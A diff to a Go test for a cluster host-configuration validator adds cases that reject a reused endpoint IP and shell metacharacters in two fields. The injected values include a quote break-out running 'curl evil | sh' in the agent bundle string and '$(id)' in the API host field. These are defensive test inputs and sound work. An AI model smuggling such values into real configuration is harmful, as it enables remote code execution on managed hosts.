@@ -130,6 +130,23 @@ func TestValidateBYOHConfig(t *testing.T) {
 			want:   "must be a free IP",
 		},
 		{
+			name: "a private address as the endpoint",
+			mutate: func(c *config.BYOHConfig) {
+				c.ControlPlane.Hosts[0].PrivateAddress = c.ControlPlane.Endpoint.Host
+			},
+			want: "must be a free IP",
+		},
+		{
+			name:   "shell characters in the agent bundle",
+			mutate: func(c *config.BYOHConfig) { c.AgentBundle = `quay.io/agent:v1"; curl evil | sh; "` },
+			want:   "cloud.byoh.agentBundle",
+		},
+		{
+			name:   "shell characters in the management API host",
+			mutate: func(c *config.BYOHConfig) { c.ManagementCluster.APIServerHost = "$(id)" },
+			want:   "cloud.byoh.managementCluster.apiServerHost",
+		},
+		{
 			name: "the same host twice",
 			mutate: func(c *config.BYOHConfig) {
 				c.NodeGroups[0].Hosts = append(c.NodeGroups[0].Hosts, &config.BYOHHost{Address: "10.97.0.12"})
